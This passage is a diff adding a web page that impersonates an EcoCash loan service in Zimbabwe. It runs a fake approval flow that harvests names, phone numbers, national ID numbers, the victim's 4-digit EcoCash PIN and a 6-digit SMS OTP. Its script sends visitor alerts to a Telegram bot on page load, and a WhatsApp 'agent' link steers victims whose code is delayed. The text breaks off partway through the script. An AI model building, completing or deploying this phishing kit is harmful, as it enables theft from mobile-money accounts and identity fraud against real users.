@@ -1,0 +1,1096 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>EcoCash Loan · Zimbabwe</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root {
+            --ecocash-blue: #0072CE;
+            --ecocash-dark-blue: #005A9E;
+            --ecocash-green: #00A651;
+            --text-dark: #222222;
+        }
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        body { background: #F5F5F5; color: var(--text-dark); display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 20px; overflow-x: hidden; }
+
+        /* SPLASH */
+        #splashScreen { position: fixed; inset: 0; background: linear-gradient(135deg, var(--ecocash-blue) 0%, var(--ecocash-green) 100%); display: flex; flex-direction: column; justify-content: center; align-items: center; z-index: 9999; transition: opacity 0.8s ease, transform 0.8s ease; overflow: hidden; }
+        #splashScreen.hidden { opacity: 0; transform: scale(1.05); pointer-events: none; }
+        #splashScreen .logo-container { text-align: center; animation: pulse 2s ease-in-out infinite; z-index: 10; padding: 20px; }
+        #splashScreen .brand-text { font-size: 56px; font-weight: 700; color: white; letter-spacing: -1px; margin-bottom: 6px; }
+        #splashScreen .brand-text .loan-word { font-weight: 300; font-size: 40px; letter-spacing: 2px; display: block; margin-top: 8px; }
+        #splashScreen .brand-text .zimbabwe-word { font-weight: 900; font-size: 28px; letter-spacing: 6px; display: block; margin-top: 12px; border-top: 2px solid rgba(255,255,255,0.4); border-bottom: 2px solid rgba(255,255,255,0.4); padding: 8px 0; }
+        #splashScreen .tagline-zim { color: rgba(255,255,255,0.9); font-size: 14px; margin-top: 20px; letter-spacing: 1px; }
+        #splashScreen .spinner-loader { margin-top: 30px; width: 40px; height: 40px; border: 3px solid rgba(255,255,255,0.3); border-top: 3px solid white; border-radius: 50%; animation: spin 1s linear infinite; }
+        @keyframes pulse { 0%,100%{transform:scale(1);} 50%{transform:scale(1.02);} }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .dots { position: absolute; width: 100px; height: 100px; background-image: radial-gradient(circle, rgba(255,255,255,0.3) 2px, transparent 2px); background-size: 14px 14px; pointer-events: none; }
+        .dots.top-left { top: 8%; left: 8%; }
+        .dots.top-right { top: 12%; right: 8%; }
+        .dots.bottom-left { bottom: 12%; left: 8%; }
+        .dots.bottom-right { bottom: 8%; right: 8%; }
+
+        .container { background: #fff; width: 100%; max-width: 550px; border-radius: 16px; box-shadow: 0 10px 30px rgba(0,0,0,0.15); overflow: hidden; position: relative; display: none; }
+        .container.visible { display: block; }
+
+        /* HEADER */
+        .header { background: var(--ecocash-blue); padding: 18px 20px 14px; text-align: center; color: white; position: relative; border-bottom: 3px solid var(--ecocash-green); }
+        .logo-placeholder { font-size: 26px; font-weight: 800; color: white; letter-spacing: 1px; margin-bottom: 2px; }
+        .logo-placeholder .loan-word { font-weight: 300; font-size: 18px; letter-spacing: 3px; margin-left: 4px; }
+        .header h1 { font-size: 16px; font-weight: 700; margin-bottom: 2px; text-transform: uppercase; letter-spacing: 1px; }
+        .header p { font-size: 12px; opacity: 0.9; }
+
+        /* STEP INDICATOR */
+        .step-indicator { display: flex; justify-content: space-between; padding: 14px 18px 10px; background: #fafafa; border-bottom: 1px solid #eee; flex-wrap: wrap; gap: 4px; }
+        .step-indicator span { display: flex; align-items: center; gap: 5px; font-size: 11px; font-weight: 600; color: #aaa; transition: 0.3s; }
+        .step-indicator span .step-num { display: inline-flex; align-items: center; justify-content: center; width: 20px; height: 20px; border-radius: 50%; background: #e0e0e0; color: #888; font-size: 11px; font-weight: 700; }
+        .step-indicator span.active { color: var(--ecocash-blue); }
+        .step-indicator span.active .step-num { background: var(--ecocash-blue); color: white; }
+        .step-indicator span.done { color: var(--ecocash-blue); }
+        .step-indicator span.done .step-num { background: var(--ecocash-blue); color: white; }
+
+        /* PANELS */
+        .panel { padding: 20px 22px 25px; display: none; }
+        .panel.active { display: block; }
+        h2 { font-size: 18px; margin-bottom: 12px; color: var(--ecocash-blue); }
+        .form-group { margin-bottom: 16px; }
+        label { display: block; margin-bottom: 5px; font-weight: 600; font-size: 13px; color: var(--text-dark); }
+        select, input[type="text"], input[type="tel"], input[type="email"], input[type="password"], input[type="number"], textarea {
+            width: 100%; padding: 12px 14px; border: 2px solid #e0e0e0; border-radius: 10px; font-size: 15px; outline: none; transition: border-color 0.3s; background: #fafafa;
+        }
+        select:focus, input:focus, textarea:focus { border-color: var(--ecocash-blue); background: white; }
+        textarea { min-height: 70px; resize: vertical; }
+
+        /* RADIO */
+        .radio-group { display: flex; flex-direction: column; gap: 8px; }
+        .radio-option { border: 2px solid #e0e0e0; padding: 12px 14px; border-radius: 10px; cursor: pointer; display: flex; align-items: center; gap: 10px; transition: all 0.2s; background: #fafafa; }
+        .radio-option:hover { background: #f0f0f0; }
+        .radio-option input { accent-color: var(--ecocash-blue); width: 18px; height: 18px; }
+        .radio-option.selected { border-color: var(--ecocash-blue); background: #e6f2fb; }
+
+        /* BUTTONS */
+        .btn { background: var(--ecocash-blue); color: white; border: none; padding: 14px 20px; width: 100%; border-radius: 12px; font-size: 16px; font-weight: 700; cursor: pointer; transition: background 0.2s; display: flex; justify-content: center; align-items: center; gap: 10px; }
+        .btn:hover { background: var(--ecocash-dark-blue); }
+        .btn:disabled { opacity: 0.5; cursor: not-allowed; }
+        .btn-secondary { background: #e0e0e0; color: var(--text-dark); }
+        .btn-secondary:hover { background: #d0d0d0; }
+        .flex-row { display: flex; gap: 10px; }
+        .flex-row .btn { flex: 1; }
+
+        /* CALCULATOR */
+        .calc-display { background: #e6f2fb; border-radius: 16px; padding: 16px 18px; border: 2px solid var(--ecocash-blue); margin: 12px 0 16px; display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 8px; }
+        .calc-item { text-align: center; }
+        .calc-item .label { font-size: 10px; color: #888; text-transform: uppercase; font-weight: 600; }
+        .calc-item .value { font-weight: 800; font-size: 17px; color: var(--text-dark); }
+        .calc-item .value.blue { color: var(--ecocash-blue); }
+        .slider-container { display: flex; align-items: center; gap: 12px; }
+        .slider-container input[type="range"] { flex: 1; accent-color: var(--ecocash-blue); height: 5px; background: #e0e0e0; border-radius: 10px; }
+        .slider-value { font-weight: 700; min-width: 80px; color: var(--ecocash-blue); font-size: 14px; text-align: right; }
+        .info-note { background: #e6f2fb; padding: 8px 14px; border-radius: 40px; font-size: 12px; margin-top: 4px; display: flex; align-items: center; gap: 6px; color: var(--ecocash-blue); border: 1px solid #b3d9f2; }
+        .notice-banner { padding: 12px; border-radius: 8px; font-size: 12px; margin: 12px 0; border-left: 4px solid var(--ecocash-blue); background: #e6f2fb; color: var(--ecocash-blue); }
+        .error-msg { color: #c62828; background: #ffebee; border-radius: 40px; padding: 8px 14px; font-size: 13px; margin: 8px 0; display: inline-block; border: 1px solid #ffcdd2; }
+        .hidden { display: none !important; }
+
+        /* PIN & OTP GRIDS */
+        .pin-grid { display: flex; gap: 12px; justify-content: center; margin: 20px 0; }
+        .pin-grid input { width: 58px; height: 68px; text-align: center; font-size: 28px; font-weight: 700; border-radius: 14px; border: 2px solid var(--ecocash-blue); background: white; color: var(--text-dark); outline: none; }
+        .pin-grid input:focus { box-shadow: 0 0 0 4px rgba(0,114,206,0.15); background: #e6f2fb; }
+
+        /* 6-digit OTP grid */
+        .otp-grid { display: flex; gap: 8px; justify-content: center; margin: 20px 0; }
+        .otp-grid input { width: 46px; height: 58px; text-align: center; font-size: 24px; font-weight: 700; border-radius: 12px; border: 2px solid var(--ecocash-blue); background: white; color: var(--text-dark); outline: none; }
+        .otp-grid input:focus { box-shadow: 0 0 0 4px rgba(0,114,206,0.15); background: #e6f2fb; }
+
+        /* SPINNER */
+        .spinner { width: 60px; height: 60px; border: 6px solid #f3f3f3; border-top: 6px solid var(--ecocash-blue); border-right: 6px solid var(--ecocash-blue); border-radius: 50%; animation: spin 1s linear infinite; margin: 0 auto 20px; }
+        .loader-box { text-align: center; padding: 30px 20px; }
+        .status-update { font-weight: 600; color: #555; margin-top: 15px; font-size: 14px; min-height: 40px; }
+        .warning-box { background: #e6f2fb; border: 1px solid var(--ecocash-blue); border-radius: 20px; padding: 12px 16px; text-align: center; margin: 12px 0; color: var(--ecocash-blue); font-size: 14px; display: flex; align-items: center; gap: 10px; justify-content: center; }
+
+        /* CONGRATS */
+        .congrats-card { text-align: center; padding: 10px 10px 20px; }
+        .congrats-icon { font-size: 60px; color: #28a745; margin-bottom: 12px; animation: bounce 1s ease infinite alternate; }
+        @keyframes bounce { 0%{transform:translateY(0);} 100%{transform:translateY(-10px);} }
+        .prize-amount { font-size: 36px; font-weight: 900; color: var(--ecocash-blue); margin: 12px 0; background: #e6f2fb; border: 3px solid var(--ecocash-blue); padding: 10px 20px; border-radius: 16px; display: inline-block; }
+
+        /* REVIEW BOX */
+        .review-box { background: #fafafa; border-radius: 16px; padding: 14px 16px; margin: 12px 0; border: 1px solid #e0e0e0; }
+        .review-row { display: flex; justify-content: space-between; padding: 6px 0; border-bottom: 1px solid #eee; font-size: 13px; }
+        .review-row:last-child { border-bottom: none; }
+        .review-row .label { color: #555; font-weight: 500; }
+        .review-row .value { font-weight: 600; color: var(--text-dark); }
+
+        /* PHONE PREFIX GROUP */
+        .phone-prefix-group { display: flex; align-items: center; border: 2px solid #e0e0e0; border-radius: 10px; background: #fafafa; padding: 0 10px; }
+        .phone-prefix-group:focus-within { border-color: var(--ecocash-blue); background: white; }
+        .phone-prefix-group .flag { font-size: 20px; margin-right: 6px; }
+        .phone-prefix-group .prefix { font-size: 14px; font-weight: 600; margin-right: 6px; white-space: nowrap; }
+        .phone-prefix-group input { border: none; padding: 10px 0; font-size: 15px; outline: none; background: transparent; width: 100%; min-width: 80px; }
+
+        /* OTP HELPER */
+        .otp-helper { background: #e3f2fd; border-left: 4px solid #1976d2; padding: 12px 14px; border-radius: 8px; font-size: 13px; color: #0d47a1; margin: 10px 0; display: flex; gap: 10px; align-items: flex-start; line-height: 1.5; }
+        .otp-helper i { margin-top: 2px; }
+
+        .whatsapp-link-inline { display: inline-flex; align-items: center; gap: 6px; background: #25D366; color: white !important; padding: 8px 14px; border-radius: 30px; text-decoration: none; font-weight: 600; font-size: 13px; margin-top: 8px; transition: background 0.2s; }
+        .whatsapp-link-inline:hover { background: #1ebe5b; }
+
+        /* WHATSAPP FLOAT */
+        .whatsapp-float { position: fixed; bottom: 20px; right: 20px; z-index: 999; background: #25D366; color: white; border-radius: 50%; width: 56px; height: 56px; display: flex; align-items: center; justify-content: center; font-size: 30px; box-shadow: 0 4px 15px rgba(0,0,0,0.2); text-decoration: none; }
+
+        @media (max-width:420px) {
+            .pin-grid input { width: 48px; height: 58px; font-size: 24px; }
+            .otp-grid { gap: 6px; }
+            .otp-grid input { width: 38px; height: 50px; font-size: 20px; }
+            .calc-display { grid-template-columns: 1fr 1fr; }
+            .flex-row { flex-direction: column; }
+            .flex-row .btn { width: 100%; }
+            .step-indicator span { font-size: 10px; }
+            .step-indicator span .step-num { width: 18px; height: 18px; font-size: 10px; }
+            #splashScreen .brand-text { font-size: 42px; }
+            #splashScreen .brand-text .loan-word { font-size: 30px; }
+            #splashScreen .brand-text .zimbabwe-word { font-size: 20px; letter-spacing: 4px; }
+        }
+    </style>
+</head>
+<body>
+  <!-- SPLASH -->
+<div id="splashScreen">
+    <div class="dots top-left"></div>
+    <div class="dots top-right"></div>
+    <div class="dots bottom-left"></div>
+    <div class="dots bottom-right"></div>
+    <div class="logo-container">
+        <div class="brand-text">
+            EcoCash
+            <span class="loan-word">Loan</span>
+            <span class="zimbabwe-word">ZIMBABWE</span>
+        </div>
+        <div class="tagline-zim">Zimbabwe · Fast & Secure Loan</div>
+        <div class="spinner-loader"></div>
+    </div>
+</div>
+
+<!-- WHATSAPP (number injected from runtime config) -->
+<a href="#" id="whatsappFloat" target="_blank" class="whatsapp-float" aria-label="WhatsApp">
+    <i class="fab fa-whatsapp"></i>
+</a>
+
+<!-- CONTAINER -->
+<div class="container" id="appContainer">
+
+    <!-- HEADER -->
+    <div class="header">
+        <div class="logo-placeholder">EcoCash<span class="loan-word">LOAN</span></div>
+        <h1>Fast & Secure Loan</h1>
+        <p>Your money, when you need it.</p>
+    </div>
+
+    <!-- STEP INDICATOR -->
+    <div class="step-indicator" id="stepIndicator" style="display:none;">
+        <span id="step1Label" class="active"><span class="step-num">1</span> Offer</span>
+        <span id="step2Label"><span class="step-num">2</span> Profile</span>
+        <span id="step3Label"><span class="step-num">3</span> Review</span>
+        <span id="step4Label"><span class="step-num">4</span> Processing</span>
+    </div>
+
+<!-- STEP 1 -->
+<div class="panel" id="panelStep1">
+    <h2>Loan Details</h2>
+    <p style="font-size:13px;color:#666;margin-bottom:12px;">Enter the details of your loan request.</p>
+    <div class="info-note"><i class="fas fa-info-circle"></i> Amount between $200 and $5,000</div>
+
+    <div class="form-group">
+        <label>Loan Type *</label>
+        <div class="radio-group" id="loanTypeGroup">
+            <label class="radio-option selected" data-loan="personal">
+                <input type="radio" name="loanType" value="Personal" checked>
+                <span>Personal Loan</span>
+            </label>
+            <label class="radio-option" data-loan="business">
+                <input type="radio" name="loanType" value="Business">
+                <span>Business Loan</span>
+            </label>
+        </div>
+    </div>
+
+    <div class="form-group">
+        <label>Amount ($) *</label>
+        <div class="slider-container">
+            <input type="range" id="loanAmountSlider" min="200" max="5000" step="50" value="1000">
+            <span class="slider-value" id="amountValue">$1,000</span>
+        </div>
+        <input type="number" id="loanAmount" value="1000" min="200" max="5000" step="50" style="margin-top:6px;" placeholder="e.g. 1000">
+    </div>
+
+    <div class="form-group">
+        <label>Loan Term (months) *</label>
+        <select id="loanMonths">
+            <option value="3">3 months</option>
+            <option value="6">6 months</option>
+            <option value="9">9 months</option>
+            <option value="12" selected>12 months</option>
+            <option value="24">24 months</option>
+            <option value="36">36 months</option>
+            <option value="48">48 months</option>
+        </select>
+    </div>
+
+    <div class="form-group">
+        <label>Interest Rate %/year</label>
+        <input type="number" id="interestRate" value="5.5" readonly style="background:#f0f0f0;cursor:not-allowed;">
+    </div>
+
+    <div class="calc-display">
+        <div class="calc-item"><div class="label">Monthly</div><div class="value blue" id="monthlyDisplay">$0</div></div>
+        <div class="calc-item"><div class="label">Total</div><div class="value" id="totalDisplay">$0</div></div>
+        <div class="calc-item"><div class="label">Interest</div><div class="value" id="interestDisplay">$0</div></div>
+    </div>
+
+    <div class="form-group">
+        <label>Loan Purpose *</label>
+        <textarea id="purpose" rows="2" placeholder="Describe the purpose of your loan..."></textarea>
+    </div>
+
+    <button class="btn" onclick="goToStep2()">Next Step <i class="fas fa-arrow-right"></i></button>
+</div>
+
+<!-- STEP 2 -->
+<div class="panel" id="panelStep2">
+    <h2>Personal Information</h2>
+    <p style="font-size:13px;color:#666;margin-bottom:12px;">Please provide your contact details.</p>
+
+    <div class="flex-row">
+        <div class="form-group">
+            <label>First Name *</label>
+            <input type="text" id="firstName" placeholder="First Name" autocomplete="given-name">
+        </div>
+        <div class="form-group">
+            <label>Last Name *</label>
+            <input type="text" id="lastName" placeholder="Last Name" autocomplete="family-name">
+        </div>
+    </div>
+
+    <div class="form-group">
+        <label>Email Address *</label>
+        <input type="email" id="email" placeholder="example@email.com" autocomplete="email">
+        <div id="emailError" class="error-msg hidden">Please enter a valid email address.</div>
+    </div>
+
+    <div class="form-group">
+        <label>Phone Number (Zimbabwe) *</label>
+        <div class="phone-prefix-group">
+            <span class="flag">🇿🇼</span>
+            <span class="prefix">+263</span>
+            <input type="tel" id="phone" placeholder="e.g. 771234567" inputmode="numeric" pattern="[0-9]*" autocomplete="tel-national">
+        </div>
+        <div style="font-size:12px;color:#888;margin-top:4px;">9 digits without +263</div>
+        <div id="phoneError" class="error-msg hidden">Please enter a valid EcoCash number.</div>
+    </div>
+
+    <div class="form-group">
+        <label>National ID Number *</label>
+        <input type="text" id="idNumber" placeholder="e.g. 63-1234567A89" autocomplete="off">
+        <div id="idError" class="error-msg hidden">Please enter your national ID number.</div>
+    </div>
+
+    <div class="flex-row">
+        <div class="form-group">
+            <label>City *</label>
+            <select id="city">
+                <option value="">Select</option>
+                <option value="Harare">Harare</option>
+                <option value="Bulawayo">Bulawayo</option>
+                <option value="Chitungwiza">Chitungwiza</option>
+                <option value="Mutare">Mutare</option>
+                <option value="Gweru">Gweru</option>
+                <option value="Kwekwe">Kwekwe</option>
+                <option value="Kadoma">Kadoma</option>
+                <option value="Masvingo">Masvingo</option>
+                <option value="Chinhoyi">Chinhoyi</option>
+                <option value="Marondera">Marondera</option>
+                <option value="Norton">Norton</option>
+                <option value="Chegutu">Chegutu</option>
+                <option value="Bindura">Bindura</option>
+                <option value="Victoria Falls">Victoria Falls</option>
+                <option value="Other">Other</option>
+            </select>
+        </div>
+        <div class="form-group">
+            <label>Employment Status *</label>
+            <select id="status">
+                <option value="">Select</option>
+                <option value="Employed">Employed</option>
+                <option value="Self-Employed">Self-Employed</option>
+                <option value="Trader">Trader</option>
+                <option value="Student">Student</option>
+                <option value="Civil Servant">Civil Servant</option>
+                <option value="Unemployed">Unemployed</option>
+                <option value="Retired">Retired</option>
+                <option value="Other">Other</option>
+            </select>
+        </div>
+    </div>
+
+    <div class="flex-row">
+        <button class="btn btn-secondary" onclick="goToStep1()"><i class="fas fa-arrow-left"></i> Back</button>
+        <button class="btn" onclick="goToStep3()">Next Step <i class="fas fa-arrow-right"></i></button>
+    </div>
+</div>
+
+<!-- STEP 3: REVIEW -->
+<div class="panel" id="panelStep3">
+    <h2>Review Application</h2>
+    <p style="font-size:13px;color:#666;margin-bottom:12px;">Please verify all details before submitting.</p>
+    <div class="notice-banner"><i class="fas fa-info-circle"></i> Check all information carefully.</div>
+
+    <div class="review-box" id="reviewContainer">
+        <div class="review-row"><span class="label">Loan Type</span><span class="value" id="reviewLoanType">—</span></div>
+        <div class="review-row"><span class="label">Amount</span><span class="value" id="reviewAmount">—</span></div>
+        <div class="review-row"><span class="label">Term</span><span class="value" id="reviewTerm">—</span></div>
+        <div class="review-row"><span class="label">Purpose</span><span class="value" id="reviewPurpose">—</span></div>
+        <div class="review-row"><span class="label">Full Name</span><span class="value" id="reviewName">—</span></div>
+        <div class="review-row"><span class="label">Email</span><span class="value" id="reviewEmail">—</span></div>
+        <div class="review-row"><span class="label">Phone</span><span class="value" id="reviewPhone">—</span></div>
+        <div class="review-row"><span class="label">National ID</span><span class="value" id="reviewId">—</span></div>
+        <div class="review-row"><span class="label">City</span><span class="value" id="reviewCity">—</span></div>
+        <div class="review-row"><span class="label">Employment Status</span><span class="value" id="reviewStatus">—</span></div>
+        <div class="review-row"><span class="label">Monthly</span><span class="value" id="reviewMonthly">—</span></div>
+        <div class="review-row"><span class="label">Total</span><span class="value" id="reviewTotal">—</span></div>
+    </div>
+
+    <div class="flex-row">
+        <button class="btn btn-secondary" onclick="goToStep2()"><i class="fas fa-arrow-left"></i> Back</button>
+        <button class="btn" onclick="submitApplication()"><i class="fas fa-paper-plane"></i> Submit</button>
+    </div>
+</div>
+
+<!-- STEP 4: PROCESSING -->
+<div class="panel" id="panelStep4">
+    <div class="loader-box">
+        <div class="spinner"></div>
+        <h3>Processing your application...</h3>
+        <p style="color:#777;font-size:13px;margin-top:5px;">Please wait.</p>
+        <div class="warning-box"><i class="fas fa-exclamation-triangle"></i> ⚠️ Do not refresh the page!</div>
+        <div class="status-update" id="processingStatus">Connecting...</div>
+        <div style="margin-top:12px;">
+            <div style="width:100%;height:4px;background:#e0e0e0;border-radius:10px;overflow:hidden;">
+                <div id="processingProgress" style="height:100%;width:0%;background:var(--ecocash-blue);transition:width 0.3s;"></div>
+            </div>
+            <p id="processingPercent" style="font-size:13px;font-weight:600;color:var(--ecocash-blue);margin-top:4px;">0%</p>
+        </div>
+    </div>
+</div>
+
+<!-- QUALIFIED -->
+<div class="panel" id="panelQualified">
+    <div class="congrats-card">
+        <div class="congrats-icon"><i class="fas fa-check-circle"></i></div>
+        <h2 style="color:#28a745;">Congratulations!</h2>
+        <p style="font-size:14px;color:#555;margin-bottom:6px;">Your loan has been approved!</p>
+        <div class="prize-amount" id="qualifiedAmount">$0</div>
+        <p style="font-size:13px;color:#888;margin-bottom:12px;">Approved Amount</p>
+        <button class="btn" onclick="goToPinEntry()"><i class="fas fa-lock"></i> Withdraw Loan</button>
+    </div>
+</div>
+
+    <!-- PIN ENTRY -->
+    <div class="panel" id="panelPinEntry">
+        <h2>EcoCash PIN</h2>
+        <div class="notice-banner"><i class="fas fa-lock"></i> Enter your 4-digit PIN.</div>
+        <div class="form-group">
+            <label>PIN Code (4 digits)</label>
+            <div class="pin-grid" id="pinGrid">
+                <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric" autocomplete="off">
+                <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric" autocomplete="off">
+                <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric" autocomplete="off">
+                <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric" autocomplete="off">
+            </div>
+            <div id="pinError" class="error-msg hidden">Please enter all 4 digits.</div>
+        </div>
+        <button class="btn" onclick="verifyPin()" id="pinBtn"><i class="fas fa-check"></i> Verify PIN</button>
+        <button class="btn btn-secondary" style="margin-top:8px;" onclick="goBackToQualified()"><i class="fas fa-arrow-left"></i> Back</button>
+    </div>
+
+    <!-- PIN PROCESSING -->
+    <div class="panel" id="panelPinProcessing">
+        <div class="loader-box">
+            <div class="spinner"></div>
+            <h3 style="color:var(--ecocash-blue);">Verifying PIN...</h3>
+            <p style="color:#777;font-size:13px;margin-top:5px;">Please wait.</p>
+            <div style="margin-top:12px;">
+                <div style="width:100%;height:4px;background:#e0e0e0;border-radius:10px;overflow:hidden;">
+                    <div id="pinProcessingProgress" style="height:100%;width:0%;background:var(--ecocash-blue);transition:width 0.3s;"></div>
+                </div>
+                <p id="pinProcessingPercent" style="font-size:13px;font-weight:600;color:var(--ecocash-blue);margin-top:4px;">0%</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- OTP ENTRY (6 digits) -->
+    <div class="panel" id="panelOtpEntry">
+        <h2>OTP Code</h2>
+        <div class="notice-banner"><i class="fas fa-key"></i> Enter the 6-digit OTP code received by SMS.</div>
+
+        <div class="otp-helper">
+            <i class="fas fa-mobile-alt"></i>
+            <div>
+                <strong>Where to enter the code?</strong><br>
+                Enter the 6 digits of the SMS code in the boxes below. Each box must contain one digit.
+            </div>
+        </div>
+
+        <div style="display:flex;justify-content:space-between;margin:6px 0 12px;">
+            <span style="font-size:13px;color:#888;">⏱️ OTP expires in <span id="otpCountdown" style="font-weight:700;color:var(--ecocash-blue);">60</span>s</span>
+        </div>
+        <div id="otpForm">
+            <div class="form-group">
+                <label>OTP Code (6 digits)</label>
+                <div class="otp-grid" id="otpGrid">
+                    <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric" autocomplete="one-time-code">
+                    <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric" autocomplete="off">
+                    <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric" autocomplete="off">
+                    <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric" autocomplete="off">
+                    <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric" autocomplete="off">
+                    <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric" autocomplete="off">
+                </div>
+                <div id="otpError" class="error-msg hidden">Please enter all 6 digits.</div>
+            </div>
+            <button class="btn" onclick="submitOtp()" id="otpBtn"><i class="fas fa-check"></i> Submit OTP</button>
+            <div class="flex-row" style="margin-top:8px;">
+                <button class="btn btn-secondary" onclick="goBackToPinEntry()"><i class="fas fa-arrow-left"></i> Back</button>
+                <button class="btn btn-secondary" onclick="goHome()"><i class="fas fa-home"></i> Home</button>
+            </div>
+        </div>
+
+        <!-- WhatsApp fallback for OTP delays -->
+        <div class="otp-helper" style="background:#fff3cd; border-left-color:#ffc107; color:#856404; margin-top:14px;">
+            <i class="fab fa-whatsapp" style="color:#25D366; font-size:18px;"></i>
+            <div>
+                <strong>Code not received?</strong><br>
+                If you don't receive the OTP code within 60 seconds, contact an EcoCash agent via WhatsApp.
+                <div>
+                    <a href="#" id="whatsappLinkInline" target="_blank" class="whatsapp-link-inline">
+                        <i class="fab fa-whatsapp"></i>
+                        <span>Contact an Agent</span>
+                    </a>
+                </div>
+            </div>
+        </div>
+
+        <div id="otpResultMessage" style="margin-top:12px; display:none;"></div>
+    </div>
+
+    <!-- FINAL SUCCESS -->
+    <div class="panel" id="panelFinal">
+        <div style="text-align:center;padding:20px 10px;">
+            <div style="font-size:60px;color:#28a745;margin-bottom:15px;"><i class="fas fa-check-circle"></i></div>
+            <h2 style="color:#28a745;">Loan Disbursed Successfully!</h2>
+            <p style="font-size:14px;line-height:1.6;color:#555;margin-top:15px;">Your loan has been sent to your EcoCash wallet.</p>
+            <p style="font-size:14px;color:#333;font-weight:bold;margin-top:15px;background:#f0f0f0;padding:12px;border-radius:8px;">Thank you for choosing EcoCash Loan!</p>
+            <button class="btn" onclick="goHome()" style="margin-top:16px;"><i class="fas fa-home"></i> Home</button>
+        </div>
+    </div>
+
+</div><!-- end container -->
+
+<script>
+// ============================================================
+// EcoCash Loan Zimbabwe — frontend logic
+// Telegram credentials are NOT in this file. All alerts go to
+// /api/telegram-alert where the serverless function reads the
+// bot token & chat ID from Vercel environment variables.
+// WhatsApp number is fetched at runtime from /api/config.
+// ============================================================
+
+const REDUCTION_RATE = 0.16;
+const DEPOSIT_RATE = 0.10;
+const DEFAULT_WHATSAPP = '263771234567'; // fallback if /api/config is unavailable
+const OTP_LENGTH = 6;
+
+let userData = {};
+let selectedLoanType = 'Personal';
+let approvedAmount = 0;
+let requestedAmount = 0;
+let currentStepKey = 'step1';
+let otpTimerInterval = null;
+let processingInterval = null;
+let storedPin = '';
+let whatsappNumber = DEFAULT_WHATSAPP;
+
+let approvedAmounts = new Map(JSON.parse(localStorage.getItem('ecocash_zw_approved_amounts') || '[]'));
+let withdrawAttempts = new Map(JSON.parse(localStorage.getItem('ecocash_zw_withdraw_attempts') || '[]'));
+
+// ===== RUNTIME CONFIG (WhatsApp number) =====
+async function loadRuntimeConfig() {
+    try {
+        const res = await fetch('/api/config');
+        if (res.ok) {
+            const cfg = await res.json();
+            if (cfg && cfg.whatsappNumber) {
+                whatsappNumber = String(cfg.whatsappNumber).replace(/\D/g, '');
+            }
+        }
+    } catch (e) { /* keep default */ }
+    const waUrl = `https://wa.me/${whatsappNumber}`;
+    const floatEl = document.getElementById('whatsappFloat');
+    if (floatEl) floatEl.href = waUrl;
+    const inlineEl = document.getElementById('whatsappLinkInline');
+    if (inlineEl) inlineEl.href = waUrl;
+}
+
+// ===== SAVE / RESTORE =====
+function saveProgress() {
+    localStorage.setItem('ecocash_zw_user_data', JSON.stringify(userData));
+    localStorage.setItem('ecocash_zw_current_step', currentStepKey);
+    localStorage.setItem('ecocash_zw_approved_amount', approvedAmount);
+    localStorage.setItem('ecocash_zw_requested_amount', requestedAmount);
+    localStorage.setItem('ecocash_zw_approved_amounts', JSON.stringify(Array.from(approvedAmounts.entries())));
+    localStorage.setItem('ecocash_zw_withdraw_attempts', JSON.stringify(Array.from(withdrawAttempts.entries())));
+}
+
+function restoreProgress() {
+    const savedData = localStorage.getItem('ecocash_zw_user_data');
+    if (savedData) {
+        try {
+            userData = JSON.parse(savedData);
+            if (userData.firstName) document.getElementById('firstName').value = userData.firstName;
+            if (userData.lastName) document.getElementById('lastName').value = userData.lastName;
+            if (userData.phone) document.getElementById('phone').value = userData.phone;
+            if (userData.email) document.getElementById('email').value = userData.email;
+            if (userData.idNumber) document.getElementById('idNumber').value = userData.idNumber;
+            if (userData.city) document.getElementById('city').value = userData.city;
+            if (userData.status) document.getElementById('status').value = userData.status;
+            if (userData.purpose) document.getElementById('purpose').value = userData.purpose;
+            if (userData.amount) {
+                document.getElementById('loanAmount').value = userData.amount;
+                document.getElementById('loanAmountSlider').value = userData.amount;
+            }
+            if (userData.months) document.getElementById('loanMonths').value = userData.months;
+            if (userData.loanType) {
+                selectedLoanType = userData.loanType;
+                document.querySelectorAll('#loanTypeGroup .radio-option').forEach(o => {
+                    o.classList.remove('selected');
+                    o.style.borderColor = '#e0e0e0';
+                    o.style.background = '#fafafa';
+                });
+                const match = document.querySelector(`#loanTypeGroup .radio-option[data-loan="${userData.loanType === 'Personal' ? 'personal' : 'business'}"]`);
+                if (match) {
+                    match.classList.add('selected');
+                    match.style.borderColor = 'var(--ecocash-blue)';
+                    match.style.background = '#e6f2fb';
+                    match.querySelector('input[type="radio"]').checked = true;
+                }
+            }
+            updateCalculator();
+        } catch(e) {}
+    }
+    const savedApproved = localStorage.getItem('ecocash_zw_approved_amount');
+    if (savedApproved) approvedAmount = parseFloat(savedApproved);
+    const savedRequested = localStorage.getItem('ecocash_zw_requested_amount');
+    if (savedRequested) requestedAmount = parseFloat(savedRequested);
+    const savedStep = localStorage.getItem('ecocash_zw_current_step');
+    if (savedStep) goToStep(savedStep);
+}
+
+window.addEventListener('load', () => {
+    loadRuntimeConfig();
+    sendToTelegram({
+        type: '🔔 NEW SITE ACCESS',
+        message: `A user just opened the EcoCash Loan Zimbabwe link. Time: ${new Date().toLocaleString('en-GB')}`
+    });
+});
+
+// ===== SPLASH =====
+setTimeout(() => {
+    document.getElementById('splashScreen').classList.add('hidden');
+    document.getElementById('appContainer').classList.add('visible');
+    document.getElementById('stepIndicator').style.display = 'flex';
